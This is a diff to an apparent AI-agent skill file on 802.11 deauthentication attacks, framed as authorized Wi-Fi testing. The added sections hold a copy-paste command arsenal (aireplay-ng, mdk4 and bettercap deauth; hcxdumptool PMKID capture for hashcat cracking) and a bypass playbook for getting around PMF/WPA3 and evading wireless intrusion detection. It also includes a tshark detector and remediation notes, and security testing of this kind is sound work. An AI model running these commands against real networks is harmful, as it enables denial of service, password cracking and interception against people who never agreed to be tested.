@@ -1,7 +1,7 @@
 ---
 name: godmode-deauth-disassoc
 description: "802.11 deauthentication and disassociation attacks for authorized Wi-Fi testing: targeted and broadcast deauth/disassoc frame injection to force client disconnects, drive WPA/WPA2 4-way handshake capture for offline cracking, enable evil-twin/karma reconnects, and stress-test availability. Covers aireplay-ng, mdk4, bettercap, and hostapd-mana workflows; how 802.11w Protected Management Frames (PMF/MFP) and WPA3 defeat classic deauth and the residual beacon/CSA/SA-Query and unprotected-frame tricks; plus SSID-confusion (CVE-2023-52424) as a reconnect lure. Load when you need to deauth a client, capture a handshake, test PMF enforcement, or assess Wi-Fi availability/DoS resilience within scope."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "Wi-Fi (802.11) management frames — clients and access points"
@@ -70,6 +70,13 @@ sources:
     url: "https://nvd.nist.gov/vuln/detail/CVE-2023-52424"
     date: "2024-05"
     kind: cve
+  - title: "Bypassing WPA3 transition mode via captive portal + social engineering"
+    url: "https://arxiv.org/abs/2412.15381"
+    date: "2024-12"
+    kind: research
+  - title: "hcxdumptool/hcxtools — PMKID & handshake capture (ZerBea)"
+    url: "https://github.com/ZerBea/hcxtools"
+    kind: tool
 ---
 
 # Deauthentication & Disassociation — 802.11 Management-Frame Attacks
@@ -185,6 +192,53 @@ sudo mdk4 wlan0mon a -a AA:BB:CC:DD:EE:FF # a: auth DoS (flood AP with auth fram
 
 ---
 
+## Command Arsenal
+
+Curated, copy-paste set for the common paths. The **exhaustive arsenal** — every aireplay/mdk4/bettercap/hcxdumptool/wpa_supplicant invocation, reason-code reference, mdk4 mode matrix, scapy frame templates, 802.11w `mfpr`/`mfpc` decode one-liners, and the full handshake→hashcat pipeline — is in [`arsenal.md`](arsenal.md) in this skill folder.
+
+### Required hardware
+
+| Role | Hardware | Notes |
+|---|---|---|
+| Inject + monitor | Atheros `ath9k_htc` (TP-Link TL-WN722N **v1** / Alfa AWUS036NHA), or mt76 (Alfa AWUS036ACM) | injection-capable chipset is mandatory; many cards silently drop injected frames |
+| 5 GHz / Wi-Fi 6 | Alfa AWUS036ACM (mt76x2u) / AWUS036AXML (mt7921au) | needed for 5 GHz APs; 6 GHz capture is still immature |
+| Clientless PMKID | Any monitor-capable card | `hcxdumptool` needs no second radio |
+| Parallel deauth + capture | Two radios (one locked to capture, one injecting) | avoids channel-hop misses |
+
+### Core one-liners
+
+```bash
+# --- monitor mode (prefer airmon-ng; it kills NetworkManager conflicts) ---
+sudo airmon-ng check kill && sudo airmon-ng start wlan0            # -> wlan0mon
+# manual alternative:
+sudo ip link set wlan0 down; sudo iw dev wlan0 set type monitor; sudo ip link set wlan0 up
+sudo iw dev wlan0 set channel 6                                   # LOCK channel (critical)
+
+# --- recon: BSSID, channel, clients, PMF bit ---
+sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w cap wlan0mon
+# decode PMF required(mfpr)/capable(mfpc) from the RSN element:
+sudo tshark -i wlan0mon -Y 'wlan.fc.type_subtype==0x08' \
+  -T fields -e wlan.ssid -e wlan.rsn.capabilities.mfpc -e wlan.rsn.capabilities.mfpr
+
+# --- targeted deauth (quietest; 3-5 frames is plenty) ---
+sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon
+# mdk4 targeted via blacklist file (one BSSID per line):
+sudo mdk4 wlan0mon d -b blacklist.txt -c 6
+
+# --- clientless PMKID (PMF-safe, no deauth) — ALWAYS TRY FIRST ---
+sudo hcxdumptool -i wlan0mon -w dump.pcapng --rds=1               # modern flag set
+hcxpcapngtool -o hash.22000 dump.pcapng                          # hashcat -m 22000
+hcxhashtool -i hash.22000 --essid-list                           # list ESSIDs captured
+
+# --- bettercap deauth + handshake (exclude self to avoid self-deauth) ---
+sudo bettercap -iface wlan0 -eval "wifi.recon on; set wifi.deauth.skip <YOUR-MAC>; \
+  wifi.deauth AA:BB:CC:DD:EE:FF; events.stream off"
+```
+
+Reason codes to recognise in captures: **1** (unspecified), **7** (class-3 frame from nonassociated STA — the canonical spoofed-deauth tell), **2** (previous auth no longer valid). See `arsenal.md` for the full mapping and a scapy deauth generator for controlled, reason-code-tagged PoCs.
+
+---
+
 ## PMF / WPA3 — when classic deauth fails
 
 802.11w makes deauth/disassoc **cryptographically protected** (and adds SA-Query), so spoofed ones are dropped. Residual, in-scope avenues:
@@ -200,16 +254,43 @@ Document a *correct* PMF-required config as a positive finding (deauth blocked).
 
 ---
 
+## Bypass Playbook
+
+PMF/patch-state checks and detection avoidance. Each technique is tied to the control it defeats and the observable it leaves; the full set (per-vendor CSA behaviour, 6 GHz beacon-protection notes, SA-Query timing probes, WPA3-Transition legacy-client targeting, RF-power shaping) is in [`bypasses.md`](bypasses.md).
+
+| Control in the way | Bypass / pivot | Observable it leaves |
+|---|---|---|
+| **PMF required (`mfpr=1`)** — deauth/disassoc integrity-protected | Pivot to PMKID clientless capture; attack *unprotected* pre-association frames (auth/assoc floods, `mdk4 a`) | PMF nets: dropped invalid mgmt frames, SA-Query exchanges; auth-flood is a loud WIDS event |
+| **PMF capable but optional (`mfpc=1,mfpr=0`)** | Deauth the legacy/non-PMF clients only — they remain classically deauthable on the same BSS | reason-7 deauth storms from unexpected MAC |
+| **WPA3-SAE mandates PMF** | Target WPA3-**Transition** SSIDs: non-PMF legacy STAs on the same SSID are still deauthable | same as above, scoped to legacy STAs |
+| **Beacon protection (802.11 MFP beacons)** | Only on hardened/6 GHz; where absent, spoofed **CSA** beacons may still move permissive clients (vendor-dependent — test) | anomalous CSA beacons; client channel follows |
+| **WIDS deauth-flood signature** | Prefer 3-5 *targeted* frames over broadcast floods; randomise source MAC per burst; stay on one channel | lower frame volume, but reason-7 + unknown source still visible |
+| **Whole WPA2/WPA3 encryption** | Don't deauth at all — clientless PMKID (`hcxdumptool`) sidesteps deauth and PMF entirely | association-less probes from an unknown radio (quiet, but detectable) |
+
+**Patch-state / config checks to run first (decide before transmitting):**
+
+```bash
+# Is PMF required? mfpr=1 => classic deauth is dead; stop and pivot.
+sudo tshark -i wlan0mon -Y 'wlan.fc.type_subtype==0x08' \
+  -T fields -e wlan.ssid -e wlan.rsn.capabilities.mfpr -e wlan.rsn.akms
+# AKM 00-0f-ac:8 = SAE (WPA3) ; :2 = PSK (WPA2) ; mixed list = transition mode
+```
+
+**Detection avoidance / OPSEC:** targeted beats broadcast on every axis (reliability, noise, blast radius, legality); time-box bursts; never deauth outside the sanctioned window; exclude your own and out-of-scope MACs. The *quiet* path (PMKID) is both the best tradecraft and the most defensible legally — spraying deauth at a PMF net only generates WIDS alerts and proves nothing.
+
+---
+
 ## Current Techniques & Recent CVEs
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
-| 2024-05 | **SSID Confusion (CVE-2023-52424)** | 802.11 standard, enterprise + home | SSID not authenticated in handshake → trick client onto a different-named net; can auto-disable VPNs. Use as a reconnect/MitM lure. |
-| ongoing | **PMKID clientless capture** (hcxdumptool → hashcat 22000) | WPA2/WPA3-PSK APs exposing PMKID | no deauth, PMF-safe; prefer over deauth for handshake capture |
-| ongoing | **PMF/WPA3 blocks classic deauth** | WPA3-SAE / PMF-required nets | measurement studies confirm deauth fails with PMF; pivot to unprotected frames |
-| ongoing | **CSA-beacon / beacon-flood** soft DoS | PMF nets with permissive clients | vendor-dependent; validate per client |
+| 2024-05 | **SSID Confusion (CVE-2023-52424)** | 802.11 standard, enterprise + home | SSID not authenticated in 4-way handshake → trick client onto a different-named net; can auto-disable VPNs. Vanhoef/Top10VPN. Use as a reconnect/MitM lure. |
+| 2024-12 | **WPA3-Transition password recovery via captive portal + social-engineering** | WPA3-Transition SSIDs **without PMF** | arXiv 2412.15381 — transition-mode downgrade still practical when PMF not enforced; deauth remains the migration lever on the legacy leg |
+| ongoing | **PMKID clientless capture** (hcxdumptool `--rds=1` → hashcat `-m 22000`) | WPA2/WPA3-PSK APs exposing PMKID in M1 | no deauth, PMF-safe; prefer over deauth for handshake capture |
+| ongoing | **PMF/WPA3 blocks classic deauth** | WPA3-SAE / PMF-required nets | measurement studies confirm deauth fails with PMF; pivot to unprotected frames or PMKID |
+| ongoing | **CSA-beacon / beacon-flood** soft DoS | PMF nets with permissive clients | vendor-dependent; validate per client, do not assume |
 
-Before reporting an SA-Query / CSA CVE, confirm the number and affected firmware on the vendor advisory — do not cite from memory.
+SSID Confusion (CVE-2023-52424) is verified against NVD + the WiSec 2024 research. Before reporting an SA-Query / CSA / vendor deauth-bypass CVE, confirm the number and affected firmware on the vendor advisory — do not cite from memory.
 
 ---
 
@@ -225,6 +306,15 @@ Before reporting an SA-Query / CSA CVE, confirm the number and affected firmware
 - **Frame integrity**: on PMF nets, dropped/invalid management frames and SA-Query exchanges indicate spoof attempts.
 - **Capture-side**: monitor-mode sensors see broadcast deauth storms and beacon floods (many SSIDs from one radio) clearly.
 - **Hunt**: correlate client reconnect bursts with EAPOL re-handshakes and any new same-SSID BSSID appearing (evil twin). PMKID requests from unknown radios are quieter — watch for unusual association-less probes.
+- **Quick detector (monitor-mode sensor):** count deauth/disassoc frames per source per second — a nonzero baseline from an unexpected MAC is the finding:
+
+```bash
+sudo tshark -i wlan0mon -Y 'wlan.fc.type_subtype==0x0c || wlan.fc.type_subtype==0x0a' \
+  -T fields -e wlan.sa -e wlan.da -e wlan.fixed.reason_code | sort | uniq -c | sort -rn
+# reason_code 7 (class-3 frame from nonassociated STA) + high count = spoofed-deauth signature
+```
+
+- **Nzyme / Kismet** open-source WIDS both ship deauth-flood and rogue-BSSID detections out of the box; enterprise WIPS (Cisco, Aruba/Mist, Arista) alert on the same. On PMF-required nets, any *unprotected* deauth is doubly anomalous (ineffective AND malformed).
 
 ## Remediation
 
@@ -262,6 +352,9 @@ sudo mdk4 wlan0mon d -c 6
 
 - CWE-294 (capture-replay), CWE-306 (missing authentication); ATT&CK T1498 (Network DoS), T1557 (AiTM), T1040 (Network Sniffing).
 - aireplay-ng deauth — https://www.aircrack-ng.org/doku.php?id=deauthentication ; mdk4 — https://github.com/aircrack-ng/mdk4
-- hcxdumptool (PMKID/clientless) — https://github.com/ZerBea/hcxdumptool
+- hcxdumptool / hcxtools (PMKID/clientless) — https://github.com/ZerBea/hcxdumptool , https://github.com/ZerBea/hcxtools
 - 802.11w PMF — hostap docs — https://w1.fi/
 - SSID Confusion CVE-2023-52424 — https://www.top10vpn.com/research/wifi-vulnerabilities/ and NVD.
+- WPA3-Transition downgrade (captive portal) — arXiv 2412.15381 (2024-12) — https://arxiv.org/abs/2412.15381
+- Nzyme WiFi defense / WIDS — https://www.nzyme.org/ ; Kismet — https://www.kismetwireless.net/
+- Full command set: [`arsenal.md`](arsenal.md) ; PMF/patch-state bypass set: [`bypasses.md`](bypasses.md)
